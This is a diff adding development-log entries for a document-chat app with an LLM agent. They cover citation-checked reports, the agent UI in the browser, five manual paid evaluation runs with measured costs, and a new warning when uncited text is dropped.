+**Verified:** ruff, ruff format and mypy (187 files) are clean. 881 unit tests in 21 files and 123
+integration tests in 7 files passed. The complete unit suite, the other integration tests and the
+frontend were not run. No call to OpenAI or Tavily was made, llama-server was not started, and the
+database has no new migration.
+
+**Not verified, needs a paid call (8.1g):** that gpt-6-luna calls `generate_report` when a report is
+asked for, and only then. That it accepts a last call which offers one tool. That 700 output tokens
+are enough for a report: if the arguments are cut off, they are not valid JSON and the report is lost.
+
+**What changed outside of reports:** the prompt is `agent@2`. The last call of every agent run now
+offers `generate_report`. Each message in the history has `"report": false`. The normal chat method
+`ChatService.answer()` and its events are unchanged.
+
+**Interview Q&A:**
+1. *How do you stop an LLM from inventing citations in a report?* It cannot write the citation into the
+   document at all. It hands in numbers, code checks each against the sources that this run really
+   read, and code writes the source list. A number that was never given is dropped with its sentence.
+2. *Why is the report a tool and not a prompt?* A tool has a JSON schema, so the output has a fixed
+   shape that code can check piece by piece. Free text would have to be parsed and filtered, and a
+   filter can miss something. Here the unsafe parts are never written by the model.
+3. *What can your check not do?* It proves that the source exists and was read in this run. It does
+   not prove that the source says what the finding says. The report tells the reader exactly that.
+
+**Gotchas:**
+- **A reply order in a test hid behind a real rule.** After a search that fills the context, tools are
+  not offered again. Two tests gave the fake model a second search as its next reply, so the last call
+  got a search, which is never carried out there.
+- **`!` got a backslash in the first version,** so "Stop!" became `Stop\!` in the saved text. It only
+  does something in front of `[`, which is escaped anyway.
+- **A result cannot fill its room to the byte.** The fit check counts every source number with three
+  digits. With the number 1 it leaves 2 bytes free.
+- **Numbers that only look like citations.** `[ 7 ]` or `[1-3]` are no citations for the filter, so
+  they would have stayed in the text and looked checked. They are taken out too.
+
+## 2026-12-19 — Phase 8.1f: The agent in the browser
+
+**Built:** The chat page can ask the agent. Two checkboxes under the input switch on agent mode and
+allow one web search. The answer shows the steps of the agent, tells the three kinds of sources
+apart, and shows a report with a button that saves it as a Markdown file. No library was added, and
+the backend was not changed.
+
+**Files:**
+- New: `frontend/src/features/chat/AgentSteps.tsx`, `steps.ts`, `DownloadReportButton.tsx`,
+  `report.ts`, `agent.test.tsx`, `sources.test.ts`, `frontend/e2e/agent.spec.ts`.
+- Changed: `src/api/types.ts`, `src/api/chat.ts`, `src/components/icons.tsx`, and in
+  `src/features/chat`: `ChatProvider.tsx`, `chat-context.ts`, `Composer.tsx`, `Conversation.tsx`,
+  `ExchangeView.tsx`, `AnswerText.tsx`, `answer-format.ts`, `SourcesPanel.tsx`, `sources.ts`,
+  `saved-chat.ts`, `useChats.ts`, `CopyButton.tsx`.
+- Tests changed: `App.test.tsx`, `history.test.tsx`, `answer-format.test.ts`, `src/test/app.tsx`.
+
+**How it works:**
+1. `ChatProvider` asks `GET /chat/agent` once. If the server does not offer the agent, or the
+   request fails, nothing new is on the page. The normal chat needs none of it.
+2. The checkbox "Agent mode" is off after every page load. With it on, a second checkbox appears:
+   "Allow one web search for this question". It only exists if the server offers the web search.
+3. A question with agent mode sends `"agent": true` and `"web_search": true|false`. A question
+   without it sends exactly what it sent before: no new key.
+4. `readAnswer()` knows a new event, `step`. Each one is added to `exchange.steps`, and
+   `AgentSteps` draws the list. A saved chat gives the same list in `message.steps`.
+5. `done.report` says if the text is a report. Then `AnswerText` reads it with
+   `parseAnswer(text, true)`, and the button "Download report (.md)" appears.
+
+**The switches, exactly:**
+- Agent mode stays on until the user switches it off. It is not saved, so a reload ends it.
+- The yes to the web search is for one question. Sending a question unticks it. Switching agent
+  mode off, choosing another model and "New Chat" untick it too.
+- The agent works with the default model only. With another model chosen, the checkbox is disabled
+  and says why. The page never changes the model: the default one costs money. Going back to the
+  default model does not switch the agent on again.
+
+**The report without a Markdown library:** the server writes the report with a fixed set of Markdown:
+headings, bullets, `**bold**` and `[n]`. Our own parser already knew all four. The one new thing is
+the backslash: `\<` means "show `<`". `parseInline()` first takes these pairs out of the line, and
+looks for bold text and citations only in the rest. So `\[1\]` can never become a citation. The
+parser has no code path that makes a link, an image or HTML, so there is nothing to switch off.
+
+**Links:** the page has exactly one kind of link to another website, in the card of a web source.
+`getWebLink()` builds it from the `url` field of the source, never from text. It must be `http` or
+`https` and have no user name in it. The link has `target="_blank"`, `rel="noopener noreferrer
+nofollow"` and `referrerPolicy="no-referrer"`, and the card always shows the site. The address in
+the "Sources" part of a report is plain text.
+
+**Problems:**
+- **Loading:** "The agent is working. This can take up to a minute…", then each step as it arrives.
+  Screen readers hear one sentence per step.
+- **Timeout** (`agent_timeout`): the steps stay, and the message says that no answer was saved but
+  the steps still count towards the daily limit.
+- **Stop:** as before. The steps that arrived stay on the page.
+- **Budget** (`agent_budget_too_low`): the message of the server, and that a question without agent
+  mode costs less and may still be possible. The checkbox is not changed for the user.
+- **Switched off on the server** (`agent_not_available`, `web_search_not_available`): the message,
+  and the page asks again what the server offers, so the checkbox goes away.
+- In every case the question goes back into the input, and it is never asked again by itself.
+
+**Key concepts:**
+- **Discriminated union:** `AnySource` is one of three shapes, and `kind` says which. After
+  `source.kind === 'web'`, TypeScript knows that `url` exists. A missing `kind` is a passage.
+- **Derived state:** `agentMode = wantsAgent && canUseAgent`. The wish is stored, the truth is
+  computed. So the page can never send a combination that the server refuses.
+- **Per-use consent:** a permission that ends after one use. A checkbox that stays ticked would
+  send the words of a later, private question to the web search.
+- **Reverse tabnabbing:** a page opened with `target="_blank"` can reach the opener through
+  `window.opener` and send it to a fake login. `rel="noopener"` cuts that.
+- **Blob download:** `new Blob([text])` plus `URL.createObjectURL()` gives the text an address that
+  only this tab knows. A link with the `download` attribute saves it. No request is made.
+- **Allow-list parser:** it knows a short list of things, and everything else is text. The opposite
+  is a block-list: parse everything, then remove what is dangerous. That one fails open.
+
+**Decisions:**
+- **Our own parser, no Markdown library.** Rejected: `react-markdown`. It would be a new dependency
+  for a format that we write ourselves, and it must be set up to refuse HTML, links and images.
+- **The web permission is for one question.** Rejected: a switch that stays on. The backend already
+  says "for this question only", and the page should not be looser than the API.
+- **Checkboxes, not a new switch component.** They are native, work with the keyboard and need no
+  code. The model picker is a plain `<select>` for the same reason.
+- **Steps are always shown, not folded away.** A run has at most a handful, and a `<details>` that
+  React opens and closes fights with the user who clicks it.
+- **The file name is the date.** Rejected: the question as the name. It is text of the user that
+  would need cleaning for every file system.
+
+**Not built:** the numbers of the sources that each step read are in the data but not on the page:
+some of them are not cited, so they would point at nothing. A report has no table of contents.
+
+**Commands:**
+```
+cd frontend
+npm run lint
+npm test
+npm run build
+npm run test:e2e   # a real Chrome, a made-up backend
+```
+
+**Verified:** `npm run lint` clean. `npm test`: 168 tests in 11 files passed (59 are new).
+`npm run build` works. `npm run test:e2e`: 42 passed (2 are new), among them the old pixel check of
+the design and a real download whose file is equal to the report of the server. Backend, unchanged:
+ruff, ruff format and mypy clean, 190 unit tests in 4 files and 48 integration tests in 2 files.
+I looked at three screenshots of the new parts at 1440 px and 390 px.
+
+**Not verified:** a real run. The frontend has only talked to made-up servers, so no real step, note
+or report of gpt-6-luna has been on this page yet. That is step 8.1g, and it needs a paid call.
+
+**Interview Q&A:**
+1. *How do you show Markdown from an LLM safely?* The model does not write the Markdown, the server
+   does, from checked pieces. The browser then uses a parser that only knows headings, lists, bold
+   text and citations. It cannot produce a link or an image, so a prompt injection has nothing to
+   aim at. React escapes every text on top of that.
+2. *Why is a "javascript:" link dangerous, and how do you stop it?* The browser runs it as code of
+   our page, with the login of the user. We parse the address with `new URL()` and accept only the
+   protocols `http:` and `https:`. A list of bad protocols would miss the next one.
+3. *How does the page stay in step with a server that streams steps?* Server-Sent Events: one
+   request, many named events. `step` adds to a list, `text` adds to the answer, `done` ends it, and
+   `error` ends it with a message. The same list comes back from the history, so a reload shows
+   the same thing.
+
+**Gotchas:**
+- **`npx prettier --write` again, and again without a config.** It reformatted 29 files. I restored
+  the 14 that I had not edited with `git checkout`, ran it with `--no-semi --single-quote
+  --print-width 100` on my own files, and put four old lines back by hand: Prettier keeps an object
+  on several lines once it was broken. The rule is in the notes of Phase 5.1c: only your own files,
+  and always with these options.
+- **A new endpoint under `/chat` took the answers of old tests.** A test helper answers by the start
+  of the path, so `/chat/agent` got the reply that was meant for the question.
+- **Helpers in a component file break the lint rule for fast refresh.** `describeStep()` and
+  `getReportFilename()` moved into `steps.ts` and `report.ts`.
+- **Behind an open dialog, the page is hidden from screen readers.** A test that looks for the
+  conversation by its role must ask for hidden elements.
+
+## 2026-12-19 — Phase 8.1g: The agent with the real model
+
+**Built:** No code. Five real runs of the agent, one per approved case, against gpt-6-luna and Tavily.
+Each was checked by hand: tools, citations, facts, time, saved history and recorded cost. The
+measured values are in `evals/results/2026-12-19-agent-manual.json`.
+
+**Files:** `evals/results/2026-12-19-agent-manual.json` (new), this entry. Nothing else changed.
+
+**How it was done:**
+1. The containers `api`, `worker` and `frontend` were rebuilt one after the other. The old ones were
+   from before Phase 8.1 and had no agent in them.
+2. One `GET /usage` to Tavily, from inside the container: plan "Researcher", 0 of 1,000 credits used.
+3. A new user, `agent-eval-20261219@example.com`, got the three sample PDFs (45 chunks).
+4. T1, T2, T4 and T5 were asked through the API by a script that asks once and never again. T3 was
+   asked through the real page in Chrome, so the same run also tested the download.
+5. After the runs, everything else was read for free: usage rows, logs, the history, and the PDF
+   pages that the answers cite.
+
+**Results:**
+
+| Case | What | Tools | Calls | Time | Cost | Verdict |
+|---|---|---|---|---|---|---|
+| T1 | Document search | search_documents | 2 | 5.6 s | $0.00045674 | partial |
+| T2 | Not in the documents | search_documents | 2 | 5.3 s | $0.00044287 | pass with a note |
+| T3 | Report and download | search_documents, generate_report | 2 | 7.5 s | $0.00051819 | pass |
+| T4 | Summary | summarize_document | 3 | 7.1 s | $0.00076133 | pass |
+| T5 | Web search | web_search | 2 | 5.5 s | $0.00025612 | pass |
+
+The five runs cost $0.00243525, and indexing the PDFs $0.00032616: $0.00276141 in all. No row is an
+estimate. Tavily: 1 credit, as its own answer says (`credits: 1.0`).
+
+**What each run showed:**
+- **T1** answered "within one hour" for the Service Desk, with the right page. The police deadline
+  (24 hours, employee handbook, page 9) is missing. The log says `uncited_text_dropped`, 74
+  characters: the model wrote more, without a valid citation after it, and the citation check took
+  it out. The user sees a shorter answer and is not told. I do not know if the passage of page 9 was
+  among the five that the search found: that is not logged, and asking again would cost money.
+- **T2** invented no price and did not use the web. But it did not refuse either: it said, with a
+  citation, that the manual names the battery and no price. `refused` is false.
+- **T3** has three findings, all correct and all on the pages they cite. The dental cost is under
+  "Not found in the sources". The file from the download button is byte-equal to the saved message.
+  After a reload the page shows the same report, the same steps and the button again.
+- **T4** read 6 of 12 parts, and both the step and the answer say so. All statements are on pages 1
+  to 5, which are those parts. The summary was a model call of its own, so the run had three.
+- **T5** searched the web once and answered 2018, with three https sources. Each link has
+  `target="_blank"`, `rel="noopener noreferrer nofollow"` and no referrer.
+
+**For every run:** the history equals the live answer (text, sources, steps, report, refused). The
+`cost_usd` of `done` equals the sum of the usage rows of the run. The logs hold no word of a
+question. No run came near a limit: at most 3 of 5 calls, 7.5 of 60 seconds, $0.00076 of $0.01,
+12,689 of 16,384 bytes.
+
+**Key concepts:**
+- **Precision before recall:** the citation check shows only what has a source. T1 is what that
+  costs: a true sentence was removed, and the answer became incomplete.
+- **Abstention:** not answering is a correct result. T2 shows two forms of it: the fixed refusal, and
+  a cited "the document does not say". Only the first one sets `refused`.
+- **A manual evaluation is not a benchmark:** one run per case shows that something can work, not
+  how often it does. The same question can go differently tomorrow.
+- **Recorded cost and billed cost:** we multiply the tokens that the API reports by the list price.
+  The bill is a different system. They should agree, but only the dashboard of OpenAI can say so.
+
+**Decisions:**
+- **Five hand-picked cases, once each.** Rejected: an agent mode for `run_evals.py`. It would be new
+  code, and 20 questions at up to $0.01 each.
+- **Nothing was repeated,** also not T1. A second try after the result is known would only be done
+  to get a better number.
+- **One user for all runs.** Its daily limit of $0.025 was the hard limit of the whole evaluation.
+
+**Limits of this evaluation:**
+- One run per case. No run tested a limit: timeout, budget, the fifth call or a full context are
+  covered by unit and integration tests only.
+- The web pages of T5 were not opened. "2018" is right, but that the pages say so was not checked.
+- The traces in Langfuse and the bill of OpenAI were not read.
+- The sample documents are small and written for this project.
+
+**Open, for you to decide (nothing was changed):**
+1. T1: should the user be told when text without a source was removed? Today only the log says it.
+2. T2: is a cited "the documents do not say" good enough, or must it be the fixed refusal?
+3. T3 lists the sources [2] and [5] as the same file and page. They are two passages of one page.
+
+**Commands:**
+```
+docker compose up -d --build api      # then worker, then frontend, one at a time
+docker compose exec -T postgres sh -c 'psql -U "$POSTGRES_USER" -d "$POSTGRES_DB"'
+# select request_id, operation, cost_usd from usage_logs order by created_at desc limit 20;
+```
+
+**Interview Q&A:**
+1. *How did you test an LLM agent with almost no money?* Mocks for everything that has a rule:
+   limits, budgets, isolation, citations. Then five real runs for what a mock cannot show: does the
+   model choose the right tool and follow the prompt. They cost a quarter of a cent.
+2. *What did the real runs find that the tests did not?* That the model sometimes writes a true
+   sentence without a citation, and the filter then removes it without a word to the user. The
+   tests check that such text is removed. Only a real run shows how often that hurts.
+3. *How do you know what a run really cost?* Every call writes a usage row before and after it,
+   with the ID of the run. The sum of these rows is the cost, and the API returns the same number
+   in `done`. Money that is only reserved shows as an estimate; here there was none.
+
+**Gotchas:**
+- **The running containers were 14 hours old and had no agent.** `docker compose ps` said
+  "healthy". Only a look inside (`ls` of the agent folder, `echo $AGENT_ENABLED`) showed it.
+- **`$$` in SQL inside `sh -c '...'` becomes the process ID.** The queries went into a file that
+  is piped into `psql`.
+- **A secret can be checked without being shown:** `[ -n "$TAVILY_API_KEY" ] && echo set`.
+- **The script for the paid run was tried dry first.** Login, checkbox and selectors were run
+  against the real page without a question, so the one paid question could not fail on a typo.
+
+## 2026-12-19 — Phase 8.1g: A warning for removed text, and the results in the README
+
+**Built:** The three open points of the real runs are decided. An answer that lost text to the
+citation check now says so, live and after a reload. The citation check itself did not change.
+The measured results of the agent are in `evals/README.md`. Two of the three web pages of T5 were
+read and state the year; the third could not be read.
+
+**Files:**
+- Backend: `services/citations.py` (`dropped`), `services/agent/service.py`, `services/chat.py`,
+  `services/chat_history.py`, `schemas/chat.py`, `models/chat.py`, new migration
+  `migrations/versions/20261219_0600_add_message_text_removed.py`.
+- Frontend: `api/types.ts`, `features/chat/chat-context.ts`, `ChatProvider.tsx`, `saved-chat.ts`,
+  `ExchangeView.tsx`.
+- Tests: `test_citations.py`, `test_agent_service.py`, `test_chat_routes.py`, and in
+  `tests/integration/`: `test_chat.py`, `test_chat_agent.py`, `test_chat_history.py`,
+  `test_migrations.py`. Frontend: `chat.test.tsx`, `agent.test.tsx`.
+- Docs: `evals/README.md`, `evals/results/2026-12-19-agent-manual.json`, this entry.
+
+**How it works:**
+1. `CitationFilter.finish()` already removed text at the end that no citation follows, and wrote
+   `uncited_text_dropped` to the log. Now it also sets `dropped = True`.
+2. The normal chat and the agent copy this into `text_removed` of the `done` event, and into the
+   new column `messages.text_removed`.
+3. The history returns `text_removed` with each message.
+4. The page shows one grey line under such an answer: "Part of this answer named no source and was
+   removed. The answer may be incomplete." The removed text itself is never sent or saved.
+
+No warning in three cases: nothing was cited at all (that is the refusal, which says more), text
+*before* a citation (it is shown, not removed), and a report (it lists what it left out itself).
+
+**The three decisions:**
+1. **T1:** warn the user, keep the check strict. Done as above.
+2. **T2:** a cited "the documents do not say this" is a correct answer, if the cited passage
+   supports it. No code change.
+3. **T3:** two passages of one page stay two sources. No code change.
+
+**The web pages of T5:** read with a plain fetch, which is free and is not a search.
+Source 1 says "The GDPR has been applicable from May 2018 onward", source 2 "has applied since
+25 May 2018". Source 3 answered HTTP 403. So 2 of 3 are verified, and one is not.
+
+**Key concepts:**
+- **Fail loud, not silent:** a safety filter that removes something should say that it did. The
+  user can then ask again, or open the source. Before, only the log knew.
+- **A flag, not the text:** the page learns *that* something was removed, never *what*. The removed
+  text is exactly the text that we do not trust.
+- **Additive migration:** a new column that is `NOT NULL` with a default in the database. Old rows
+  read as `false`, and old code that does not name the column can still insert. PostgreSQL keeps
+  such a default in its catalog, so no row is rewritten and the table is not locked for long.
+- **Old data stays honest:** the T1 answer in the database reads `false`. That means "not
+  recorded", because it was written before the column. I did not set it by hand.
+
+**Decisions:**
+- **A column, not a key inside `steps` or `sources`.** Rejected: `steps` is NULL for the normal
+  chat, which loses text in the same way, and `sources` is a list of citations. A flag about the
+  message belongs to the message.
+- **One fixed sentence in the page.** Rejected: to add the sentence to the answer text on the
+  server. It would be saved as if the model had written it, copied with the answer, and be
+  English for ever.
+- **The README of the evals, not a new one in the root.** There is no `README.md` in the root:
+  PLAN.md has it in Phase 11.1. `evals/README.md` is where the other measured results are.
+- **No rebuild of the containers.** Free memory was 0.9 GB. The running API is the old code, and
+  it works with the new column. The warning appears after the next build.
+
+**Commands:**
+```
+# backend/
+uv run alembic upgrade head          # adds messages.text_removed
+uv run pytest tests/test_citations.py tests/test_agent_service.py tests/test_chat_routes.py
+uv run pytest -m integration tests/integration/test_chat.py tests/integration/test_chat_agent.py \
+  tests/integration/test_chat_history.py tests/integration/test_migrations.py
+# frontend/
+npm run lint && npm test && npm run build
+# to see the warning in the real page (when memory allows), from the root, one at a time:
+docker compose up -d --build api
+docker compose up -d --build frontend
+```
+
+**Interview Q&A:**
+1. *Your citation filter removes text. How does the user know?* The `done` event and the saved
+   message carry `text_removed`. The page shows one line under the answer. The filter is as strict
+   as before: we tell the user about the gap, we do not fill it.
+2. *Why not show the removed text greyed out?* Because it has no source. Showing it "with a
+   warning" is how unsupported claims get read and believed. Also, the server never sends it, so
+   a changed client cannot show it either.
+3. *How do you add a `NOT NULL` column to a table that is in use?* With a default in the database.
+   Then old rows have a value, old code can insert without naming the column, and new code can
+   be deployed after the migration. A test migrates an old database with rows in it, and compares
+   every row before and after.
+
+**Gotchas:**
+- **A test that compares the whole `done` event** failed when the event got one more key. Fixed
+  by adding the key to the expected value, not by loosening the comparison.
+- **The older migration test went to "head"** and compared rows. With one more migration, "head"
+  has one more column. The test now leaves the newer column out of its comparison.
+- **`done.text` had no full stop:** the filter shows text up to the citation, so "Cats sleep [1]."
+  with a dropped end becomes "Cats sleep [1]". My first expected value was wrong, not the code.
+- **Backup before the migration:** `pg_dump -Fc`, restored into a scratch database and compared
+  by counts and a checksum of the messages, then the scratch database was dropped.
